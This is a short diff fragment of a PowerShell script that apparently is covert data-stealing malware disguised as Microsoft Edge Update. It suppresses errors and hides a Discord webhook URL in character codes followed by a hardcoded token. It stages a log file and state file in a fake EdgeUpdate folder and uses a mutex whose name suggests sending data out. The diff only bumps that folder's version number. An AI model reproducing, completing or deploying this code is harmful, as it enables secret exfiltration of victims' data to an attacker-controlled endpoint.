@@ -1,7 +1,7 @@
 $ErrorActionPreference = "SilentlyContinue"
 $k1 = -join ([int[]](104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47) | % { [char]$_ })
 $hk = $k1 + "1574502" + "039323545742" + "/" + "FGJ91Pysy7zdQwD64rLO" + "frSyMa9-c5o-g8_29n5sEqz" + "Lr2KS96o9sWrPx5Zp7uY3ukUt"
-$dir = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.196.0"
+$dir = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.196.1"
 $log = "$dir\data.log"; $posF = "$dir\state.bin"
 
 $mtx = New-Object Threading.Mutex($false, "EdgeUpdSendMtx")
